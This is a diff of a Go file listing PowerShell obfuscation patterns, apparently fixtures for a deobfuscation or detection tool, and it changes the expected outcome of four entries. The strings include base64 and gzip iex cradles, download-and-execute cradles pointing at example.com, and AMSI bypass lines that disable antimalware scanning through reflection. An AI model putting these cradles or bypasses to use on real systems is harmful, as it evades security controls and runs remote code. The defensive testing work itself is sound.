@@ -56,9 +56,9 @@ var patterns = []pattern{
 	{"b64-twice", `$b='{B8B8}';$u=[Text.Encoding]::UTF8;iex($u.GetString([Convert]::FromBase64String($u.GetString([Convert]::FromBase64String($b)))))`, ""},
 	{"b64-bytes-join", `$b=[Convert]::FromBase64String('{B8}');iex(-join($b|%{[char]$_}))`, ""},
 	{"b64-bytes-chars", `$b=[Convert]::FromBase64String('{B8}');iex(-join[char[]]$b)`, ""},
-	{"b64-after-if", `$b='{B8}';if($PSVersionTable.PSVersion.Major -ge 3){iex([Text.Encoding]::UTF8.GetString([Convert]::FromBase64String($b)))}`, control},
-	{"b64-in-try", `$b='{B8}';try{iex([Text.Encoding]::UTF8.GetString([Convert]::FromBase64String($b)))}catch{}`, control},
-	{"b64-function", `function d($s){[Text.Encoding]::UTF8.GetString([Convert]::FromBase64String($s))};iex (d '{B8}')`, control},
+	{"b64-after-if", `$b='{B8}';if($PSVersionTable.PSVersion.Major -ge 3){iex([Text.Encoding]::UTF8.GetString([Convert]::FromBase64String($b)))}`, ""},
+	{"b64-in-try", `$b='{B8}';try{iex([Text.Encoding]::UTF8.GetString([Convert]::FromBase64String($b)))}catch{}`, ""},
+	{"b64-function", `function d($s){[Text.Encoding]::UTF8.GetString([Convert]::FromBase64String($s))};iex (d '{B8}')`, ""},
 
 	// gzip and deflate
 	{"gzip-cradle", `$s=New-Object IO.MemoryStream(,[Convert]::FromBase64String('{GZ}'));IEX (New-Object IO.StreamReader(New-Object IO.Compression.GzipStream($s,[IO.Compression.CompressionMode]::Decompress))).ReadToEnd()`, ""},
@@ -138,7 +138,7 @@ var patterns = []pattern{
 	{"iex-format", `$b='{B8}';&('{1}{0}' -f 'ex','i')([Text.Encoding]::UTF8.GetString([Convert]::FromBase64String($b)))`, ""},
 	{"format-url", `iex ('{2}{0}{1}' -f 'lient).DownloadString(''http://exam','ple.com/format-url'')','IEX (New-Object Net.WebC')`, ""},
 	{"amsi-split", `$a='System.Management.Automation.A'+'msiUtils';[Ref].Assembly.GetType($a).GetField('am'+'siInitFailed','NonPublic,Static').SetValue($null,$true);iex ('IEX (New-Object Net.WebClient).Downlo'+'adString(''http://exam'+'ple.com/amsi-split'')')`, ""},
-	{"amsi-then-b64", `[Ref].Assembly.GetType('System.Management.Automation.Am'+'siUtils').GetField('amsiIn'+'itFailed','NonPublic,Static').SetValue($null,$true);$b='{B8}';iex([Text.Encoding]::UTF8.GetString([Convert]::FromBase64String($b)))`, killed},
+	{"amsi-then-b64", `[Ref].Assembly.GetType('System.Management.Automation.Am'+'siUtils').GetField('amsiIn'+'itFailed','NonPublic,Static').SetValue($null,$true);$b='{B8}';iex([Text.Encoding]::UTF8.GetString([Convert]::FromBase64String($b)))`, ""},
 	{"start-job", `$b='{B8}';Start-Job -ScriptBlock ([scriptblock]::Create([Text.Encoding]::UTF8.GetString([Convert]::FromBase64String($b))))`, ""},
 }
 
